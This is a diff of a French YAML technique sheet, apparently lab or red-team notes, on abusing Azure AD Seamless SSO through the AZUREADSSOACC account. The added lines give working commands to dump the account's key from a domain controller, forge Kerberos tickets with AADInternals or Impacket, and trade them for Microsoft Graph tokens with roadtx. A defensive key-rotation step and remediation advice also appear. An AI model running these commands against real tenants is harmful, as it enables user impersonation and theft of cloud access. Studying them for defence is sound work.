@@ -38,6 +38,7 @@ sections:
       - "**Parade** : réinitialiser la clé du compte, MFA conditionnelle, envisager la désactivation."
   - titre: Outils
     points:
-      - "`impacket-ticketer -aesKey <clé> -domain-sid <sid> -domain <GUID tenant> -spn HTTP/autologon.microsoftazuread-sso.com utilisateur`"
-      - "`roadtx browser --autologin`"
-      - "AADInternals pour la rotation de la clé"
+
+      - "Clé du compte `AZUREADSSOACC` (sur le DC synchronisé) : `impacket-secretsdump -just-dc-user AZUREADSSOACC domaine.lab/administrateur@10.0.0.10` ; AADInternals `Get-AADIntDesktopSSO -AccessToken <jeton_PTA>` lit le statut, `Set-AADIntDesktopSSO -AccessToken <jeton_PTA> -DomainName domaine.lab -Password 'NouveauMdp!'` fait tourner la clé."
+      - "Forger le ticket : AADInternals `Get-AADIntKerberosTicket -Password <mdp_AZUREADSSOACC> -Sid <SID_utilisateur> -AADUserPrincipalName utilisateur@domaine.lab` (RC4 ou `-Crypto AES`), ou Impacket `ticketer.py -aesKey <clé> -domain-sid <SID> -domain <royaume_du_compte> -spn HTTP/autologon.microsoftazuread-sso.com utilisateur`."
+      - "L'utiliser : `roadtx desktopsso -t <tenant> --krbtoken <ticket_base64> -r msgraph --tokens-stdout` (WS-Trust `windowstransport`) ; sans `--krbtoken`, la même commande envoie utilisateur et mot de passe (`usernamemixed`)."
